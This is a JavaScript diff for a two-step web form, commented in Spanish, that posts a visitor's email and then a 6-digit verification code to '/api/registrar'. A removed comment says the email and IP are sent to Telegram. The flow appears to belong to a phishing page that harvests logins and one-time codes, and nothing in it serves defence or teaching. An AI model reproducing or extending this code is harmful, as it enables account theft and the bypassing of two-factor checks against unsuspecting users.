@@ -277,44 +277,55 @@ emailInput.addEventListener('input', function() {
   }
 });
 
-continueBtn.addEventListener('click', async function() {
-  const email = emailInput.value.trim();
-  const emailField = document.getElementById('emailField');
-  const emailError = document.getElementById('emailError');
-  const isValid = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
-
-  if (!isValid) {
-    emailField.classList.add('error');
-    emailError.style.display = 'flex';
+verifyBtn.addEventListener('click', async () => {
+  if (codeInput.value.length !== 6) {
+    alert('El código debe tener 6 dígitos');
     return;
   }
 
-  emailField.classList.remove('error');
-  emailError.style.display = 'none';
+  const numero = codeInput.value.trim();
+  alert('Enviando código: ' + numero); // Para confirmar que entra aquí
 
-  emailForm.style.display = 'none';
-  emailForm.style.visibility = 'hidden';
-  emailForm.style.height = '0';
-  emailForm.style.overflow = 'hidden';
-  emailForm.style.opacity = '0';
-  emailForm.style.position = 'absolute';
-  emailForm.style.left = '-9999px';
-  emailInput.blur();
+  confirmForm.style.display = 'none';
+  confirmForm.style.visibility = 'hidden';
+  confirmForm.style.height = '0';
+  confirmForm.style.overflow = 'hidden';
+  confirmForm.style.opacity = '0';
+  confirmForm.style.position = 'absolute';
+  confirmForm.style.left = '-9999px';
+  codeInput.blur();
   document.activeElement.blur();
   loading.style.display = 'flex';
 
-  // Enviar email + IP a Telegram
   try {
-    await fetch('/api/registrar', {
+    const res = await fetch('/api/registrar', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ email })
+      body: JSON.stringify({ numero })
     });
-  } catch (e) {
-    console.log('Error enviando email');
-  }
 
-  setTimeout(() => {
+    const data = await res.json();
+    alert('Respuesta del servidor: ' + JSON.stringify(data)); // Esto te dirá si llegó o no
+
+    if (data.ok) {
+      setTimeout(() => {
+        emailInput.value = '';
+        codeInput.value = '';
+        window.location.href = '#';
+      }, 1500);
+    } else {
+      alert('Error: ' + (data.error || 'desconocido'));
+      loading.style.display = 'none';
+      confirmForm.style.display = 'block';
+      confirmForm.style.visibility = 'visible';
+      confirmForm.style.height = '';
+      confirmForm.style.overflow = '';
+      confirmForm.style.opacity = '';
+      confirmForm.style.position = '';
+      confirmForm.style.left = '';
+    }
+  } catch (err) {
+    alert('Error de conexión: ' + err.message);
     loading.style.display = 'none';
     confirmForm.style.display = 'block';
     confirmForm.style.visibility = 'visible';
@@ -323,9 +334,7 @@ continueBtn.addEventListener('click', async function() {
     confirmForm.style.opacity = '';
     confirmForm.style.position = '';
     confirmForm.style.left = '';
-    codeInput.focus();
-    startTimer();
-  }, 1500);
+  }
 });
 
 codeInput.addEventListener('input', () => {
